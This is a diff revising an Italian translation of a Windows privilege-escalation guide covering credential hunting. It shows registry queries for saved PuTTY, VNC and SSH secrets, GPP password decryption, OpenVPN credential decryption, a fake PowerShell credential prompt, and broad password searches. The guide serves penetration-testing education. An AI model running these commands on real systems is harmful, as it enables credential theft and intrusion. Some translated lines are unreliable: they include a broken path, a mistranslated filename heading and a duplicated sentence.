 reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s | findstr "HKEY_CURRENT_USER HostName PortNumber UserName PublicKeyFile PortForwardings ConnectionSharing ProxyPassword ProxyUsername" #Check the values saved in each session, user/password could be there
 ```
 
-Solar-PuTTY è un gestore di sessioni separato. Il suo archivio nativo cifrato può trovarsi in `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat`, mentre un backup delle sessioni esportato può chiamarsi `sessions-backup.dat` ed essere salvato altrove. La [guida all’esportazione di SolarWinds](https://thwack.solarwinds.com/discussion/comment/115591) afferma che le esportazioni sono cifrate con password e possono contenere sessioni, chiavi, script, tag e relazioni; il [forum di supporto](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) indica dove si trova l’archivio nativo. Controlla prima le autorizzazioni e i percorsi dei file. Trovare uno dei due file non rivela la relativa password né dimostra che le credenziali salvate siano ancora valide o dispongano di privilegi maggiori.
+Solar-PuTTY è un gestore di sessioni distinto. Il suo archivio nativo crittografato potrebbe trovarsi in `%APPDATA%\SolarWinds\FreeTools\Solar-PuTTY\data.dat`, mentre un backup delle sessioni esportato può chiamarsi `sessions-backup.dat` ed essere archiviato altrove. La [guida all'esportazione di SolarWinds](https://thwack.solarwinds.com/discussion/comment/115591) spiega che le esportazioni sono protette da password e possono contenere sessioni, chiavi, script, tag e relazioni; il suo [forum di supporto](https://thwack.solarwinds.com/discussion/4520/saved-session-lost) indica l'archivio nativo. Verifica prima i permessi e i percorsi dei file. Trovare uno dei due file non rivela la relativa password né dimostra che eventuali credenziali salvate siano ancora valide o dispongano di privilegi maggiori.
 
-### Chiavi host SSH di PuTTY
+### <span class="translation-source-anchor" id="putty-ssh-host-keys"></span>Chiavi host SSH di PuTTY
 
 ```
 reg query HKCU\Software\SimonTatham\PuTTY\SshHostKeys\
 ```
 
-### Chiavi SSH nel registro
+### <span class="translation-source-anchor" id="ssh-keys-in-registry"></span>Chiavi SSH nel registro
 
-Le chiavi private SSH possono essere archiviate nella chiave del registro `HKCU\Software\OpenSSH\Agent\Keys`, quindi controlla se contiene qualcosa di interessante:
+Le chiavi private SSH possono essere archiviate nella chiave del Registro di sistema `HKCU\Software\OpenSSH\Agent\Keys`, quindi verifica se contiene qualcosa di interessante:
 
 ```bash
 reg query 'HKEY_CURRENT_USER\Software\OpenSSH\Agent\Keys'
 ```
 
-Se trovi una voce all'interno di quel percorso, probabilmente si tratta di una chiave SSH salvata. È memorizzata crittografata, ma può essere facilmente decifrata usando [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract).\
-Maggiori informazioni su questa tecnica qui: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
+Se trovi una voce in quel percorso, probabilmente si tratta di una chiave SSH salvata. È archiviata in forma crittografata, ma può essere decifrata facilmente usando [https://github.com/ropnop/windows_sshagent_extract](https://github.com/ropnop/windows_sshagent_extract).\
+Altre informazioni su questa tecnica: [https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)<sup>[[37]](#references)</sup>
 
 Se il servizio `ssh-agent` non è in esecuzione e vuoi che si avvii automaticamente all'avvio, esegui:
 
@@ -1696,9 +1698,9 @@ Get-Service ssh-agent | Set-Service -StartupType Automatic -PassThru | Start-Ser
 ```
 
 > [!TIP]
-> Sembra che questa tecnica non sia più valida. Ho provato a creare alcune chiavi ssh, aggiungerle con `ssh-add` e accedere a una macchina tramite ssh. La chiave di registro HKCU\Software\OpenSSH\Agent\Keys non esiste e procmon non ha rilevato l'uso di `dpapi.dll` durante l'autenticazione con chiave asimmetrica.
+> Questa tecnica sembra non essere più valida. Ho provato a creare alcune chiavi SSH, ad aggiungerle con `ssh-add` e ad accedere a una macchina tramite SSH. Il Registro di sistema HKCU\Software\OpenSSH\Agent\Keys non esiste e Procmon non ha rilevato l'uso di `dpapi.dll` durante l'autenticazione con chiave asimmetrica.
 
-### File di installazione automatica
+### <span class="translation-source-anchor" id="unattended-files"></span>File di installazione automatica
 
 ```
 C:\Windows\sysprep\sysprep.xml
@@ -1738,7 +1740,7 @@ Contenuto di esempio:
     </UserAccounts>
 ```
 
-### Backup di SAM e SYSTEM
+### <span class="translation-source-anchor" id="sam--system-backups"></span>Backup di SAM e SYSTEM
 
 ```bash
 # Usually %SYSTEMROOT% = C:\Windows
@@ -1750,9 +1752,9 @@ Contenuto di esempio:
 %SYSTEMROOT%\System32\config\RegBack\system
 ```
 
-I file di backup Windows Imaging (`.wim`) leggibili possono contenere anche hive offline `SAM`, `SECURITY` e `SYSTEM`. Dai priorità alle directory di backup o delle immagini accessibili localmente e controlla i **nomi dei membri** di un'immagine prima di estrarre qualsiasi cosa; il solo nome di un file `.wim` non dimostra che le hive siano esposte, e le immagini standard `install.wim`, `boot.wim` e di ripristino sono spesso false piste. Una condivisione SMB è un percorso di accesso distinto e va controllata solo se rientra nell'ambito dell'attività. Consulta le [indicazioni di Microsoft sulle immagini Windows](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) e il [riferimento ai file hive del registro](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives).
+I file di backup di Windows Imaging (`.wim`) leggibili possono contenere anche hive offline di `SAM`, `SECURITY` e `SYSTEM`. Dai priorità alle directory di backup o delle immagini accessibili localmente e controlla i **nomi dei file contenuti** in un'immagine prima di estrarre qualsiasi cosa; il solo nome di un file `.wim` non dimostra che contenga hive accessibili, e i comuni file `install.wim`, `boot.wim` e le immagini di ripristino sono spesso falsi indizi. Una condivisione SMB è un percorso di accesso separato e va controllata solo quando rientra nell'ambito dell'analisi. Consulta le [indicazioni di Microsoft per le immagini di Windows](https://learn.microsoft.com/en-us/windows-hardware/manufacture/desktop/work-with-windows-images) e il [riferimento ai file hive del Registro di sistema](https://learn.microsoft.com/en-us/windows/win32/sysinfo/registry-hives).
 
-### Credenziali cloud
+### <span class="translation-source-anchor" id="cloud-credentials"></span>Credenziali cloud
 
 ```bash
 #From user home
@@ -1764,17 +1766,17 @@ AppData\Roaming\gcloud\access_tokens.db
 .azure\azureProfile.json
 ```
 
-### McAfee SiteList.xml
+### <span class="translation-source-anchor" id="mcafee-sitelistxml"></span>McAfee ElencoSiti.xml
 
 Cerca un file chiamato **SiteList.xml**
 
-### Password GPP memorizzata nella cache
+### <span class="translation-source-anchor" id="cached-gpp-password"></span>Password GPP memorizzata nella cache
 
-In passato era disponibile una funzionalità che consentiva di distribuire account di amministratore locale personalizzati su un gruppo di macchine tramite Group Policy Preferences (GPP). Tuttavia, questo metodo presentava gravi vulnerabilità di sicurezza. Innanzitutto, gli Group Policy Objects (GPO), archiviati come file XML in SYSVOL, erano accessibili a qualsiasi utente del dominio. In secondo luogo, le password contenute in questi GPP, crittografate con AES256 usando una chiave predefinita documentata pubblicamente, potevano essere decrittate da qualsiasi utente autenticato. Ciò comportava un rischio serio, poiché poteva consentire agli utenti di ottenere privilegi elevati.
+In passato era disponibile una funzionalità che consentiva di distribuire account di amministratore locale personalizzati su un gruppo di computer tramite le Preferenze Criteri di gruppo (GPP). Tuttavia, questo metodo presentava gravi falle di sicurezza. Innanzitutto, gli oggetti Criteri di gruppo (GPO), archiviati come file XML in SYSVOL, erano accessibili a qualsiasi utente del dominio. In secondo luogo, le password contenute in queste GPP, crittografate con AES256 usando una chiave predefinita documentata pubblicamente, potevano essere decrittate da qualsiasi utente autenticato. Ciò comportava un grave rischio, poiché gli utenti avrebbero potuto ottenere privilegi elevati.
 
-Per mitigare questo rischio, è stata sviluppata una funzione per cercare i file GPP memorizzati localmente nella cache che contengono un campo "cpassword" non vuoto. Quando trova un file di questo tipo, la funzione decritta la password e restituisce un oggetto PowerShell personalizzato. Questo oggetto include dettagli sul GPP e sul percorso del file, facilitando l'identificazione e la correzione di questa vulnerabilità di sicurezza.
+Per mitigare questo rischio, è stata sviluppata una funzione per cercare i file GPP memorizzati localmente nella cache e contenenti un campo "cpassword" non vuoto. Quando trova un file di questo tipo, la funzione decritta la password e restituisce un oggetto PowerShell personalizzato. Questo oggetto include dettagli sulla GPP e sulla posizione del file, agevolando l'identificazione e la correzione di questa vulnerabilità di sicurezza.
 
-Cerca questi file in `C:\ProgramData\Microsoft\Group Policy\history` o in _**C:\Documents and Settings\All Users\Application Data\Microsoft\Group Policy\history** (prima di W Vista)_:
+Cerca questi file in `C:\ProgramData\Microsoft\Group Policy\history` oppure in _**C:\Documents e Settings\All Users\Application Data\Microsoft\Group Policy\history** (prima di Windows Vista)_ :
 
 - Groups.xml
 - Services.xml
@@ -1783,20 +1785,20 @@ Cerca questi file in `C:\ProgramData\Microsoft\Group Policy\history` o in _**C:\
 - Printers.xml
 - Drives.xml
 
-**Per decrittare il cPassword:**
+**Per decrittare cPassword:**
 
 ```bash
 #To decrypt these passwords you can decrypt it using
 gpp-decrypt j1Uyj3Vx8TY9LtLZil2uAuZkFQA/4latT76ZwgdHdhw
 ```
 
-Usare crackmapexec per ottenere le password:
+Usa crackmapexec per ottenere le password:
 
 ```bash
 crackmapexec smb 10.10.10.10 -u username -p pwd -M gpp_autologin
 ```
 
-### Configurazione Web IIS
+### <span class="translation-source-anchor" id="iis-web-config"></span>Configurazione Web IIS
 
 ```bash
 Get-Childitem –Path C:\inetpub\ -Include web.config -File -Recurse -ErrorAction SilentlyContinue
@@ -1825,18 +1827,18 @@ Esempio di web.config con credenziali:
 </authentication>
 ```
 
-### Archivi di backup in una webroot IIS
+### <span class="translation-source-anchor" id="backup-archives-in-an-iis-webroot"></span>Archivi di backup nella webroot di IIS
 
-Un vecchio backup ZIP collocato direttamente in una webroot esposta può rivelare file di configurazione precedenti e credenziali riutilizzabili. Verifica il percorso fisico configurato per il sito e controlla se l'archivio è effettivamente raggiungibile via HTTP prima di considerarlo un'esposizione. Il percorso predefinito `C:\inetpub\wwwroot` è solo un possibile candidato. Un rapido inventario locale può elencare nomi e dimensioni senza aprire gli archivi:
+Un vecchio backup ZIP collocato direttamente in una webroot pubblicata può esporre file di configurazione precedenti e credenziali riutilizzabili. Prima di considerarlo un'esposizione, verifica il percorso fisico configurato per il sito e controlla se l'archivio è effettivamente raggiungibile tramite HTTP. Il percorso predefinito `C:\inetpub\wwwroot` è solo un possibile candidato. Un rapido inventario locale può elencare nomi e dimensioni senza aprire gli archivi:
 
 ```powershell
 Get-ChildItem -LiteralPath 'C:\inetpub\wwwroot' -File -Filter '*.zip' -ErrorAction SilentlyContinue |
   Where-Object Name -Match 'backup' | Select-Object Name, Length
 ```
 
-Il nome di un archivio non dimostra che contenga un segreto né che una credenziale recuperata conceda privilegi maggiori.
+Il nome di un archivio non dimostra che contenga un segreto né che una credenziale recuperata consenta di ottenere privilegi più elevati.
 
-### Credenziali OpenVPN
+### <span class="translation-source-anchor" id="openvpn-credentials"></span>Credenziali OpenVPN
 
 ```csharp
 Add-Type -AssemblyName System.Security
@@ -1858,7 +1860,7 @@ foreach ($item in $items)
 }
 ```
 
-### Log
+### <span class="translation-source-anchor" id="logs"></span>Registri
 
 ```bash
 # IIS
@@ -1868,9 +1870,9 @@ C:\inetpub\logs\LogFiles\*
 Get-Childitem –Path C:\ -Include access.log,error.log -File -Recurse -ErrorAction SilentlyContinue
 ```
 
-### Chiedere le credenziali
+### <span class="translation-source-anchor" id="ask-for-credentials"></span>Richiedere le credenziali
 
-Puoi sempre **chiedere all'utente di inserire le proprie credenziali o persino quelle di un altro utente** se pensi che possa conoscerle (nota che chiedere direttamente al client le **credenziali** è davvero **rischioso**):
+Puoi sempre **chiedere all’utente di inserire le sue credenziali o quelle di un altro utente** se pensi che possa conoscerle (tieni presente che **chiedere** direttamente al cliente le **credenziali** è davvero **rischioso**):
 
 ```bash
 $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::UserDomainName+'\'+[Environment]::UserName,[Environment]::UserDomainName); $cred.getnetworkcredential().password
@@ -1880,9 +1882,9 @@ $cred = $host.ui.promptforcredential('Failed Authentication','',[Environment]::U
 $cred.GetNetworkCredential() | fl
 ```
 
-### **Possibili nomi di file contenenti credenziali**
+### <span class="translation-source-anchor" id="possible-filenames-containing-credentials"></span>**Possibili nomi di file contenenti credenziali**
 
-File noti che in passato contenevano **password** in **testo in chiaro** o in **Base64**
+File noti per aver contenuto, in passato, **password** in **testo in chiaro** o **Base64**
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -1949,7 +1951,7 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-#### Variante dell'elenco dei nomi file senza l'estensione Password Safe
+#### <span class="translation-source-anchor" id="filename-list-variant-without-the-password-safe-extension"></span>Variante dell’elenco di nomi file senza l’estensione di Password Safe
 
 ```bash
 $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history
@@ -2015,18 +2017,18 @@ TypedURLs       #IE
 %USERPROFILE%\LocalS~1\Tempor~1\Content.IE5\index.dat
 ```
 
-I database Password Safe v3 usano comunemente l'estensione `.psafe3`. Considera un nome file corrispondente come un possibile vault cifrato; la sua presenza non dimostra che tu possa leggerlo, sbloccarlo o usare le credenziali memorizzate. Quando esamini dove sono archiviati questi file, controlla i profili utente accessibili e le radici di condivisione file configurate.
+I database di Password Safe v3 usano comunemente l’estensione `.psafe3`. Considera un nome file corrispondente come un possibile archivio crittografato; la sua presenza non dimostra che tu possa leggerlo, sbloccarlo o utilizzare le credenziali archiviate. Quando esamini dove sono archiviati questi file, controlla i profili utente accessibili e le radici di condivisione file configurate.
 
-Anche un file KeePass `.kdbx` leggibile è soltanto un indizio della presenza di un vault cifrato. Per sbloccarlo servono la master password effettiva e gli eventuali key file o fattori dell'account configurati. Se un'analisi autorizzata rileva una coppia hash LM:NT in una voce, verifica l'account indicato e che l'hash NT sia aggiornato e accettato dal servizio NTLM del target prima di valutare [pass-the-hash](../ntlm/README.md#pass-the-hash). Una voce del vault non conferisce di per sé privilegi di Administrator o SYSTEM; devono essere disponibili anche l'accesso al servizio remoto, i diritti dell'account e qualsiasi passaggio separato per l'esecuzione del servizio. L'inventario dovrebbe riportare il percorso del vault e se è leggibile, senza mostrare il database o le credenziali memorizzate.
+Anche un file KeePass `.kdbx` leggibile è soltanto un indizio della presenza di un archivio crittografato. Per sbloccarlo occorrono la password principale effettiva e tutti gli eventuali fattori configurati, come un file chiave o un account. Se una verifica autorizzata rileva in una voce una coppia di hash LM:NT, verifica l’account indicato e che l’hash NT sia attuale e accettato dal servizio NTLM di destinazione, prima di valutare [pass-the-hash](../ntlm/README.md#pass-the-hash). Una voce nell’archivio non conferisce di per sé i diritti di Administrator o SYSTEM; devono essere disponibili anche l’accesso al servizio remoto, i diritti dell’account e qualsiasi passaggio separato di esecuzione del servizio. L’inventario dovrebbe indicare il percorso e la leggibilità dell’archivio, senza stampare il database o le credenziali memorizzate.
 
-Cerca tutti i file proposti:
+Cerca in tutti i file proposti:
 
 ```
 cd C:\
 dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd == .gitconfig == .git-credentials == Dockerfile == docker-compose.yml == access_tokens.db == accessTokens.json == azureProfile.json == appcmd.exe == scclient.exe == *.gpg$ == *.pgp$ == *config*.php == elasticsearch.y*ml == kibana.y*ml == *.p12$ == *.cer$ == known_hosts == *id_rsa* == *id_dsa* == *.ovpn == tomcat-users.xml == web.config == *.kdbx == *.psafe3 == KeePass.config == Ntds.dit == SAM == SYSTEM == security == software == FreeSSHDservice.ini == sysprep.inf == sysprep.xml == *vnc*.ini == *vnc*.c*nf* == *vnc*.txt == *vnc*.xml == php.ini == https.conf == https-xampp.conf == my.ini == my.cnf == access.log == error.log == server.xml == ConsoleHost_history.txt == pagefile.sys == NetSetup.log == iis6.log == AppEvent.Evt == SecEvent.Evt == default.sav == security.sav == software.sav == system.sav == ntuser.dat == index.dat == bash.exe == wsl.exe 2>nul | findstr /v ".dll"
 ```
 
-#### Variante del comando di ricerca senza l'estensione Password Safe
+#### <span class="translation-source-anchor" id="search-command-variant-without-the-password-safe-extension"></span>Variante del comando di ricerca senza l’estensione di Password Safe
 
 ```
 cd C:\
@@ -2037,21 +2039,21 @@ dir /s/b /A:-D RDCMan.settings == *.rdg == *_history* == httpd.conf == .htpasswd
 Get-Childitem –Path C:\ -Include *unattend*,*sysprep* -File -Recurse -ErrorAction SilentlyContinue | where {($_.Name -like "*.xml" -or $_.Name -like "*.txt" -or $_.Name -like "*.ini")}
 ```
 
-### Credenziali nel Cestino
+### <span class="translation-source-anchor" id="credentials-in-the-recyclebin"></span>Credenziali nel Cestino
 
-Dovresti controllare anche il Cestino per cercare eventuali credenziali
+Dovresti controllare anche il Cestino per cercare eventuali credenziali al suo interno
 
-Controlla le voci accessibili del Cestino per individuare backup e archivi di configurazione eliminati, oltre ai file i cui nomi menzionano esplicitamente credenziali. Un backup `.7z`, `.zip` o `.rar` utile può avere mesi ed essere stato salvato con un nome comune. Windows memorizza il percorso originale e l'ora di eliminazione in un record `$I` e il file eliminato nella voce `$R` associata; esamina i metadati e verifica l'accesso in lettura dell'identità corrente prima di aprire un archivio. La visibilità dipende dal volume, dal SID dell'utente e dalle autorizzazioni dei file, quindi un elenco vuoto non dimostra che non esista alcun backup recuperabile. Considera il nome di un archivio un elemento da esaminare, non la prova che contenga un segreto valido.
+Controlla le voci accessibili del Cestino alla ricerca di backup eliminati e archivi di configurazione, oltre che di file il cui nome menzioni esplicitamente le credenziali. Un backup utile `.7z`, `.zip` o `.rar` può avere diversi mesi e un nome file comune. Windows memorizza il percorso originale e l’ora di eliminazione in un record `$I` e il file eliminato nella voce associata `$R`; prima di aprire un archivio, esamina i metadati e verifica che l’identità corrente disponga dell’accesso in lettura. La visibilità dipende dal volume, dal SID utente e dalle autorizzazioni dei file, quindi un elenco vuoto non dimostra che non esista alcun backup recuperabile. Considera il nome di un archivio come un elemento da esaminare, non come prova che contenga un segreto valido.
 
-Anche un `.pfx` eliminato e accessibile può essere un indizio di **code-signing**. Se contiene una chiave privata accessibile, la chiave può firmare uno script PowerShell modificato; [PowerShell richiede un certificato di code-signing con una chiave privata](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature) e [le regole publisher di AppLocker valutano l'identità del firmatario e l'ambito della regola](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). Per l'esecuzione tra account, l'identità corrente deve poter modificare lo script specifico, una regola effettiva deve accettare la firma risultante per lo script e l'account di destinazione, e un'attività pianificata o un altro componente con privilegi superiori deve effettivamente eseguirlo. Il nome di un file `.pfx`, il soggetto del certificato o la sola possibilità di scrivere lo script non dimostrano che la catena sia completa. Esamina i metadati, le ACL, i criteri e il comando pianificato prima di aprire materiale contenente chiavi private o avviare l'attività.
+Anche un file `.pfx` eliminato ma accessibile può essere un indizio relativo alla **firma del codice** . Se contiene una chiave privata accessibile, la chiave può firmare uno script PowerShell modificato; [PowerShell richiede un certificato di firma del codice con una chiave privata](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/set-authenticodesignature), e [le regole di AppLocker basate sull'editore valutano l'identità del firmatario e l'ambito della regola](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/understanding-the-publisher-rule-condition-in-applocker). L'esecuzione tra account richiede che l'identità corrente possa modificare lo script specifico, che una regola effettiva accetti la firma risultante per lo script e l'account di destinazione e che un'attività pianificata o un altro processo con privilegi più elevati lo esegua effettivamente. Un nome file `.pfx`, il soggetto di un certificato o uno script scrivibile, da soli, non dimostrano l'esistenza di questa catena. Esamina i metadati, gli ACL, i criteri e il comando pianificato prima di aprire materiale contenente chiavi private o di avviare l'attività.
 
-Esamina anche i database accessibili dei profili dei client di messaggistica, le note e i file ricevuti per cercare indizi sulle credenziali. Un'esportazione della chiave di ripristino BitLocker può essere salvata in formato HTML o TXT, talvolta all'interno di un archivio di backup con un nome specifico. Tale materiale può consentire l'accesso a un volume dati crittografato distinto che contiene backup più vecchi; esamina il volume e l'archivio solo se hai l'autorizzazione. Se un backup include `NTDS.dit`, il recupero offline delle credenziali di dominio richiede anche l'hive `SYSTEM` corrispondente, come descritto nel [flusso di lavoro per backup e gruppi privilegiati](../active-directory-methodology/privileged-groups-and-token-privileges.md). I nomi dei file e un volume bloccato, da soli, non dimostrano che esista una chiave di ripristino utilizzabile o un backup di dominio.
+Esamina inoltre i database accessibili dei profili dei client di messaggistica, le note e i file ricevuti alla ricerca di indizi sulle credenziali. Un'esportazione della chiave di ripristino di BitLocker può essere archiviata in formato HTML o TXT, talvolta all'interno di un archivio di backup con nome. Tale materiale può consentire l'accesso a un volume di dati crittografato separato che contiene backup meno recenti; esamina il volume e l'archivio solo se l'accesso è autorizzato. Se un backup include `NTDS.dit`, il ripristino offline delle credenziali di dominio richiede anche l'hive `SYSTEM` corrispondente, come descritto nel [flusso di lavoro per backup e gruppi con privilegi](../active-directory-methodology/privileged-groups-and-token-privileges.md). I nomi dei file e un volume bloccato, da soli, non dimostrano l'esistenza di una chiave di ripristino utilizzabile o di un backup di dominio.
 
-Per **recuperare le password** salvate da diversi programmi puoi usare: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
+Per **recuperare le password** salvate da diversi programmi, puoi usare: [http://www.nirsoft.net/password_recovery_tools.html](http://www.nirsoft.net/password_recovery_tools.html)
 
-### All'interno del registro
+### <span class="translation-source-anchor" id="inside-the-registry"></span>Nel registro
 
-**Altre possibili chiavi del registro contenenti credenziali**
+**Altre possibili chiavi di registro contenenti credenziali**
 
 ```bash
 reg query "HKCU\Software\ORL\WinVNC3\Password"
@@ -2062,15 +2064,15 @@ reg query "HKCU\Software\OpenSSH\Agent\Key"
 
 [**Estrai le chiavi OpenSSH dal registro.**](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent/)
 
-### Cronologia dei browser
+### <span class="translation-source-anchor" id="browsers-history"></span>Cronologia dei browser
 
-Dovresti controllare la presenza di database in cui sono archiviate le password di **Chrome o Firefox**.\
-Dovresti controllare la presenza di database in cui sono archiviate le password di **Chrome, Edge o Firefox**.\
-Controlla anche la cronologia, i segnalibri e i preferiti dei browser: potrebbero contenere **password**.
+Dovresti cercare i database in cui sono archiviate le password di **Chrome o Firefox** .\
+Dovresti cercare i database in cui sono archiviate le password di **Chrome, Edge o Firefox** .\
+Controlla anche la cronologia, i segnalibri e i preferiti dei browser: potrebbero contenere **password** .
 
-Per il profilo **Default** convenzionale di Edge dell'utente corrente, `Login Data` si trova in `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default`, mentre `Local State` si trova nella directory principale `User Data`. [Microsoft documenta la posizione predefinita del profilo](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); un altro profilo o un criterio `UserDataDir` può modificarla. La sola presenza dei file è un indizio di un archivio di credenziali: verifica che i file siano leggibili, che sia disponibile il contesto DPAPI dell'utente pertinente o altro materiale chiave autorizzato e se un login salvato appartiene a un account con privilegi più elevati. La sola enumerazione dei percorsi non richiede di aprire il database né di stampare password decrittate.
+Nel profilo **Default** standard di Edge dell'utente corrente, `Login Data` si trova in `%LOCALAPPDATA%\Microsoft\Edge\User Data\Default`, mentre `Local State` si trova nella directory padre `User Data`. [Microsoft documenta il percorso predefinito del profilo](https://learn.microsoft.com/en-us/deployedge/edge-learnmore-create-user-directory-vars); un altro profilo o un criterio `UserDataDir` può modificarlo. La presenza dei file è solo un indizio della possibile esistenza di un archivio di credenziali: verifica che i file siano leggibili, che sia disponibile il contesto DPAPI dell'utente interessato o altro materiale chiave autorizzato e che un accesso salvato appartenga a un account con privilegi superiori. La sola enumerazione dei percorsi non richiede di aprire il database né di visualizzare password decrittate.
 
-Per Firefox, [Mozilla documenta](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) che `key4.db` e `logins.json` di un profilo sono rispettivamente il file della chiave e quello dei login crittografati. La loro presenza è solo un indizio: verifica che entrambi i file siano leggibili, che esistano voci salvate e che una Primary Password protegga la chiave, prima di concludere che le credenziali siano utilizzabili. Se una credenziale recuperata appartiene a un account di dominio, esamina separatamente i diritti effettivi di controllo dei gruppi di quell'account e i [diritti di lettura o decrittazione della password LAPS](../active-directory-methodology/laps.md) del gruppo; i soli artefatti del browser non dimostrano un percorso verso privilegi di amministratore.
+Per Firefox, [Mozilla documenta](https://support.mozilla.org/en-US/kb/recovering-important-data-from-an-old-profile) che `key4.db` e `logins.json` di un profilo sono rispettivamente il file della chiave e quello degli accessi crittografati. La loro presenza è solo un indizio: verifica che entrambi i file siano leggibili, che esistano voci salvate e che una password principale protegga la chiave prima di concludere che le credenziali siano utilizzabili. Se una credenziale recuperata appartiene a un account di dominio, esamina separatamente i diritti effettivi di controllo dei gruppi di quell'account e i [diritti di lettura o decrittazione delle password LAPS](../active-directory-methodology/laps.md) del gruppo; i soli artefatti del browser non dimostrano la possibilità di ottenere privilegi di amministratore.
 
 Strumenti per estrarre le password dai browser:
 
@@ -2079,28 +2081,28 @@ Strumenti per estrarre le password dai browser:
 - [**SharpChromium**](https://github.com/djhohnstein/SharpChromium)
 - [**SharpDPAPI**](https://github.com/GhostPack/SharpDPAPI)
 
-### **Sovrascrittura di DLL COM**
+### <span class="translation-source-anchor" id="com-dll-overwriting"></span>**Sovrascrittura di DLL COM**
 
-Il **Component Object Model (COM)** è una tecnologia integrata nel sistema operativo Windows che consente l'**intercomunicazione** tra componenti software scritti in linguaggi diversi. Ogni componente COM è **identificato tramite un class ID (CLSID)** e ciascun componente espone funzionalità tramite una o più interfacce, identificate da interface ID (IID).
+**Component Object Model (COM)** è una tecnologia integrata nel sistema operativo Windows che consente la **comunicazione** tra componenti software sviluppati in linguaggi diversi. Ogni componente COM è **identificato tramite un ID di classe (CLSID)** e ciascun componente espone funzionalità attraverso una o più interfacce, identificate tramite ID di interfaccia (IID).
 
-Le classi e le interfacce COM sono definite rispettivamente nel registro sotto **HKEY\CLASSES\ROOT\CLSID** e **HKEY\CLASSES\ROOT\Interface**. Questo registro viene creato unendo **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.**
+Le classi e le interfacce COM sono definite nel registro rispettivamente in **HKEY\CLASSES\ROOT\CLSID** e **HKEY\CLASSES\ROOT\Interface** . Questo registro viene creato unendo **HKEY\LOCAL\MACHINE\Software\Classes** + **HKEY\CURRENT\USER\Software\Classes** = **HKEY\CLASSES\ROOT.**
 
-All'interno dei CLSID di questo registro è possibile trovare la sottochiave **InProcServer32**, che contiene un **valore predefinito** che punta a una **DLL** e un valore chiamato **ThreadingModel**, che può essere **Apartment** (a thread singolo), **Free** (a thread multipli), **Both** (a thread singolo o multipli) o **Neutral** (thread neutral).
+All'interno dei CLSID di questo registro è possibile trovare la sottochiave **InProcServer32** , che contiene un **valore predefinito** che punta a una **DLL** e un valore chiamato **ThreadingModel** , che può essere **Apartment** (a thread singolo), **Free** (a thread multipli), **Both** (singolo o multiplo) oppure **Neutral** (indipendente dai thread).
 
-![Cronologia dei browser - Sovrascrittura di DLL COM: All'interno dei CLSID di questo registro è possibile trovare la sottochiave InProcServer32, che contiene un valore predefinito che punta a una DLL e un valore...](<../../images/image (729).png>)
+![Cronologia dei browser - Sovrascrittura di DLL COM: all'interno dei CLSID di questo registro è possibile trovare la sottochiave InProcServer32, che contiene un valore predefinito che punta a una DLL e un valore...](<../../images/image (729).png>)
 
-In sostanza, se riesci a **sovrascrivere una delle DLL** che verranno eseguite, potresti **escalare i privilegi** se tale DLL viene eseguita da un utente diverso.
+In pratica, se si riesce a **sovrascrivere una qualsiasi delle DLL** che verranno eseguite, è possibile **escalare i privilegi** se tale DLL viene eseguita da un altro utente.
 
-Per scoprire come gli attacker usano COM Hijacking come meccanismo di persistenza, consulta:
+Per scoprire come gli aggressori usano il dirottamento COM come meccanismo di persistenza, consulta:
 
 
 {{#ref}}
 com-hijacking.md
 {{#endref}}
 
-### **Ricerca generica di password in file e registro**
+### <span class="translation-source-anchor" id="generic-password-search-in-files-and-registry"></span>**Ricerca di password generiche nei file e nel registro**
 
-**Ricerca nei contenuti dei file**
+**Ricerca del contenuto dei file**
 
 ```bash
 cd C:\ & findstr /SI /M "password" *.xml *.ini *.txt
@@ -2108,7 +2110,7 @@ findstr /si password *.xml *.ini *.txt *.config
 findstr /spin "password" *.*
 ```
 
-**Cerca un file con un nome specifico**
+**Ricerca di un file con un determinato nome**
 
 ```bash
 dir /S /B *pass*.txt == *pass*.xml == *pass*.ini == *cred* == *vnc* == *.config*
@@ -2116,7 +2118,7 @@ where /R C:\ user.txt
 where /R C:\ *.ini
 ```
 
-**Cerca nel registro i nomi delle chiavi e le password**
+**Ricerca nel registro di nomi di chiavi e password**
 
 ```bash
 REG QUERY HKLM /F "password" /t REG_SZ /S /K
@@ -2125,10 +2127,10 @@ REG QUERY HKLM /F "password" /t REG_SZ /S /d
 REG QUERY HKCU /F "password" /t REG_SZ /S /d
 ```
 
-### Strumenti che cercano password
+### <span class="translation-source-anchor" id="tools-that-search-for-passwords"></span>Strumenti per cercare password
 
-[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **è un plugin msf** che ho creato per **eseguire automaticamente ogni modulo POST di metasploit che cerca credenziali** all'interno della vittima.\
